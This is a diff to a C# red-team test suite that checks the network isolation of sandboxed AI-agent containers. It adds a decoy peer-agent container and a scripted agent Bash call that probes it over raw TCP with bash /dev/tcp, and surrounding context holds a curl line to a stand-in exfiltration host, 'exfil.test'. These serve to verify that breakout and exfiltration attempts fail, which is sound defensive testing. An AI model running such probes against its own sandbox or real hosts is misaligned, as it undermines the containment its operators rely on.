@@ -90,8 +90,27 @@ public sealed class RedTeamFixture : ToolStackFixture
         return o.Trim();
     }
 
+    /// <summary>Another agent's container (P3-6): a listener on a throwaway slot-like network that no run of this stack leases.</summary>
+    public string OtherAgentName => N("otheragent");
+    public string OtherAgentIp { get; private set; } = "";
+    public string OtherAgentIpOnAgents { get; private set; } = "";
+    public string OtherAgentId12 { get; private set; } = "";
+
     protected override async Task<string> StartExtrasAsync()
     {
+        if (await TestSlotNetworks.CreateAsync(N("otherslot")) is { Length: > 0 } oe) return oe;
+        _networks.Add(N("otherslot"));
+        if (await StartContainer(OtherAgentName, ["--network", N("otherslot"), "--entrypoint", "node"], ClaudeImage, "-e",
+                "require('net').createServer(s=>s.end('other-agent')).listen(9000)") is { Length: > 0 } oa) return oa;
+        // Also on the shared agents network (where agents ran before P3-6): an agent that ran there instead of on a leased slot
+        // would reach it, and check 18 would fail. Its address on each network is probed.
+        if (await Run("other agent on the agents network", "network", "connect", N("agents"), OtherAgentName) is { Length: > 0 } oc) return oc;
+        OtherAgentIpOnAgents = await AddressOf(OtherAgentName, N("agents"));
+        OtherAgentIp = await AddressOf(OtherAgentName, N("otherslot"));
+        var (_, otherId, _) = await Docker("inspect", OtherAgentName, "--format", "{{.Id}}");
+        OtherAgentId12 = otherId.Trim().Length >= 12 ? otherId.Trim()[..12] : "";
+        if (OtherAgentIp.Length == 0 || OtherAgentIpOnAgents.Length == 0 || OtherAgentId12.Length == 0) return "could not read the other agent's address.";
+
         foreach (var n in new[] { N("agents"), N("tools"), N("origin"), N("fakeup") })
         {
             var (c, o, _) = await Docker("network", "inspect", n, "--format", "{{range .IPAM.Config}}{{.Gateway}} {{end}}");
@@ -651,6 +670,14 @@ public sealed class RedTeamTests(RedTeamFixture fx, ITestOutputHelper output) : 
                       "echo DIRECT; curl -sS -m 8 -o /dev/null -w 'status=%{http_code}' https://exfil.test/ 2>&1; echo END17",
             description = "r17",
         });
+        // P3-6: another agent's container (its address, its name, its short id) over raw TCP (bash /dev/tcp: curl would use the proxy),
+        // and the model gateway as the positive control that the probe itself works from this container.
+        d.Add("r18", "Bash", new
+        {
+            command = string.Join("; ", new[] { fx.OtherAgentIp, fx.OtherAgentIpOnAgents, fx.OtherAgentName, fx.OtherAgentId12 }
+                          .Select(t => TestSlotNetworks.TcpProbeScript(t, 9000))) + "; " + TestSlotNetworks.TcpProbeScript("model-gw", 8080) + "; echo END18",
+            description = "r18",
+        });
         await fx.ScriptAsync(d.Calls);
         await fx.FinalAsync(new { outcome = "COMPLETE", detail = "Designed.", section_update = new { strategy = "replace", content = "Design text." } });
         rig.Stdout.Clear();
@@ -699,6 +726,17 @@ public sealed class RedTeamTests(RedTeamFixture fx, ITestOutputHelper output) : 
             Result(dres, d, "r17") is not null && tr17.Contains("END17", StringComparison.Ordinal),
             $"through the allowed host: {Short(fronted)}; direct to the other host: {Short(tr17[(tr17.IndexOf("DIRECT", StringComparison.Ordinal) < 0 ? 0 : tr17.IndexOf("DIRECT", StringComparison.Ordinal))..])}",
             label: "RECORDED");
+
+        var tr18 = Result(dres, d, "r18")?.Text ?? "";
+        var probes = Regex.Matches(tr18, @"target=(\S+) rc=(\d+) msg=([^\n]*)").Select(m => (Target: m.Groups[1].Value, Rc: int.Parse(m.Groups[2].Value), Msg: m.Groups[3].Value)).ToList();
+        var others = probes.Where(p => p.Target != "model-gw").ToList();
+        // refused / unreachable / unresolvable / timed out (rc 124) is a refusal; a missing probe tool (127, "command not found") is not
+        bool Refused((string Target, int Rc, string Msg) p) =>
+            p.Rc is 1 or 124 && !p.Msg.Contains("not found", StringComparison.OrdinalIgnoreCase)
+            && (p.Rc == 124 || Regex.IsMatch(p.Msg, "unreachable|refused|timed out|No route|Name or service not known|Temporary failure|resolve", RegexOptions.IgnoreCase));
+        Check("18", "Another agent's container (its address, name and short id) over raw TCP, with the model gateway as the control", "all three refused or unresolvable; the gateway connects",
+            others.Count == 4 && others.All(Refused) && probes.Any(p => p.Target == "model-gw" && p.Rc == 0) && tr18.Contains("END18", StringComparison.Ordinal),
+            Short(tr18));
 
         // the design section was written by the trusted step; research still sits in its own flagged section
         Assert.Equal(Designed, (await rig.Board.GetCardAsync(card, ct)).ColumnId);
